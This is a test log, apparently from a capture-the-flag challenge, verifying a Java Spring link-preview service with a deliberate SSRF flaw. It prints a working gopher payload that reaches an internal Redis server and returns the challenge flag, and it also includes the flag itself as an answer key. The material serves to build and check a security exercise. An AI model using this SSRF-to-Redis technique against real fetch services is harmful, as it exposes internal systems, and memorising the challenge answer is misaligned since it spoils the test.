@@ -1,0 +1,27 @@
+=== ssrf-java-spring smoke test | base=http://127.0.0.1:18004 ===
+[INFO] SSRF gopher payload: gopher://redis:6379/_GET%20range%3Aflag%0D%0A
+[PASS] healthz returns 200 UP | HTTP 200 {"status":"UP"}
+[PASS] home page is the light link-preview tool | HTTP 200 bytes=2420
+[PASS] home page hides challenge hints, flag form and implementation words | no SSRF/Redis/gopher/flag/hint words in HTML
+[PASS] static assets are reachable and reveal no implementation hints | app.js HTTP 200, style.css HTTP 200
+[PASS] demo article page is reachable | HTTP 200
+[PASS] normal preview of demo article returns title, content and status | HTTP 200 title=春季新品素材包 · 使用说明 status=HTTP 200 elapsedMs=15
+[PASS] normal preview of app home page works | HTTP 200 title=素材预览 status=HTTP 200
+[PASS] normal preview of /healthz works and contains no flag | HTTP 200 title=127.0.0.1:8080 content={"status":"UP"}
+[PASS] empty url is rejected with 400 | HTTP 400 {"success":false,"status":"获取失败","content":"","title":"链接预览","error":"请输入要预览的链接"}
+[PASS] missing url parameter is rejected with 400 | HTTP 400 {"success":false,"status":"获取失败","content":"","title":"链接预览","error":"请输入要预览的链接"}
+[PASS] file:// scheme is refused by the fetcher | HTTP 200 success=False error=无法获取该链接的内容：curl: (1) Protocol "file" not supported or disabled in libcurl
+[PASS] plain HTTP request to redis does not expose the stored flag | HTTP 200 success=False error=无法获取该链接的内容：curl: (52) Empty reply from server
+[PASS] SSRF gopher payload returns Redis bulk reply with flag | HTTP 200 success=True content=$31
+flag{dev_ssrf_java_spring_2026}
+[PASS] extracted flag equals injected expected flag | expected=flag{dev_ssrf_java_spring_2026} extracted=flag{dev_ssrf_java_spring_2026}
+[PASS] gopher preview shows Redis host title and fetched status | title=redis:6379 status=已获取 elapsedMs=1634
+[PASS] /verify rejects wrong flag | HTTP 200 {"passed":false}
+[PASS] /verify treats missing flag as not passed | HTTP 200 {"passed":false}
+[PASS] /verify treats empty flag as not passed | HTTP 200 {"passed":false}
+[PASS] /verify treats non-string flag as not passed | HTTP 200 {"passed":false}
+[PASS] /verify accepts flag extracted via SSRF and does not echo it | HTTP 200 {"passed":true}
+[PASS] previewing GET /verify does not leak flag | HTTP 200 upstream_status=405 content={"timestamp":"2026-12-29T13:08:13.194+00:00","status":405,"error":"Method Not Allowed","pa
+[PASS] public pages, health, static assets and /verify never contain the extracted flag | checked /, /healthz, /app.js, /style.css, /demo/article.html, /verify (wrong flag response)
+[PASS] home page and health endpoint do not contain the expected flag | no flag in HTML or health JSON
+=== RESULT: 23/23 checks passed, 0 failed ===
